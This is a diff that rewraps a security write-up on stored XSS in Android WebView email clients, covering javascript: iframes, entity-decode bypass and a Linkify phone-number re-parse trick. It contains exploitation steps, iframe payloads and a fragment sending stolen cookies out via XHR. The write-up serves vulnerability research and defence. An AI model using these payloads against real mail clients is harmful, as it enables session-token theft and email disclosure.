@@ -2,21 +2,32 @@
 
 ## Overview
 
-Mobile email clients rendering HTML in Android WebView may block `<script>` tags while permitting `<iframe src="javascript:...">`. When WebView doesn't enforce same-origin isolation between iframe and parent document, injected JavaScript runs in parent context with full DOM access. Secondary bypass — locale-dependent phone number auto-linking causing HTML re-parsing — forces execution of otherwise-inert payloads.
+Mobile email clients rendering HTML in Android WebView may block `<script>` tags
+while permitting `<iframe src="javascript:...">`. When WebView doesn't enforce
+same-origin isolation between iframe and parent document, injected JavaScript
+runs in parent context with full DOM access. Secondary bypass — locale-dependent
+phone number auto-linking causing HTML re-parsing — forces execution of
+otherwise-inert payloads.
 
 ## Indicators
 
-- Email WebView strips `<script>` but doesn't sanitize `<iframe src="javascript:...">`
+- Email WebView strips `<script>` but doesn't sanitize `<iframe
+  src="javascript:...">`
 - Server-side HTML entity escaping reversed by client-side renderer
-- WebView doesn't enforce SOP between iframe and parent — `window.top.document` accessible from iframe JS
-- Android's phone number auto-linking (`Linkify`) active; CSS values matching phone patterns trigger HTML re-parse
+- WebView doesn't enforce SOP between iframe and parent — `window.top.document`
+  accessible from iframe JS
+- Android's phone number auto-linking (`Linkify`) active; CSS values matching
+  phone patterns trigger HTML re-parse
 - WebView with `setJavaScriptEnabled(true)` and no `javascript:` scheme guard
 
 ## Exploitation
 
-1. **Probe HTML filter:** Send test email with `<script>alert(1)</script>` AND `<iframe src="javascript:alert(1)">`. Confirm script stripped but iframe rendered.
+1. **Probe HTML filter:** Send test email with `<script>alert(1)</script>` AND
+   `<iframe src="javascript:alert(1)">`. Confirm script stripped but iframe
+   rendered.
 
-2. **Identify entity-decode pattern:** Send HTML-entity-encoded payload. If client decodes and renders, server-side escaping provides no protection.
+2. **Identify entity-decode pattern:** Send HTML-entity-encoded payload. If
+   client decodes and renders, server-side escaping provides no protection.
 
 3. **Trigger locale-dependent phone auto-linking:**
 
@@ -64,7 +75,8 @@ xhr.send("data=" + encodeURIComponent(data) + "&cookies=" + encodeURIComponent(d
 
 Server encodes: `&lt;iframe src=&quot;javascript:alert(1)&quot;&gt;`
 
-Client decodes before WebView render → produces: `<iframe src="javascript:alert(1)">`
+Client decodes before WebView render → produces: `<iframe
+src="javascript:alert(1)">`
 
 ### Locale-specific trigger
 
@@ -76,7 +88,8 @@ Client decodes before WebView render → produces: `<iframe src="javascript:aler
 <iframe src="javascript:alert(1)" style="left:-800-555-0100px;" src=h>
 ```
 
-When Linkify fires, it re-wraps text nodes in `<a href="tel:...">`, triggering second HTML parse — bypassing one-time scan.
+When Linkify fires, it re-wraps text nodes in `<a href="tel:...">`, triggering
+second HTML parse — bypassing one-time scan.
 
 ## Validation
 
@@ -111,8 +124,15 @@ Observe inbound request. `t=` timestamp = JS executed in headless backend.
 
 ## Key Takeaways
 
-- WebViews with `setJavaScriptEnabled(true)` don't automatically apply same-origin isolation between `javascript:` iframe and parent. Tag-level filtering missing `<iframe src="javascript:...">`, `<img onerror>`, `<svg onload>`.
-- Server-side escaping insufficient if client decodes HTML entities before rendering — sanitize at or after final render-time decode.
-- Linkify phone detection is locale-sensitive — test across locales (UK, US, AU).
-- Where to look: any app rendering HTML email, push notifications, or in-app messages in WebView.
-- **Severity: P2** — stored XSS with cross-context DOM access enabling session token theft and email disclosure.
+- WebViews with `setJavaScriptEnabled(true)` don't automatically apply
+  same-origin isolation between `javascript:` iframe and parent. Tag-level
+  filtering missing `<iframe src="javascript:...">`, `<img onerror>`, `<svg
+  onload>`.
+- Server-side escaping insufficient if client decodes HTML entities before
+  rendering — sanitize at or after final render-time decode.
+- Linkify phone detection is locale-sensitive — test across locales (UK, US,
+  AU).
+- Where to look: any app rendering HTML email, push notifications, or in-app
+  messages in WebView.
+- **Severity: P2** — stored XSS with cross-context DOM access enabling session
+  token theft and email disclosure.
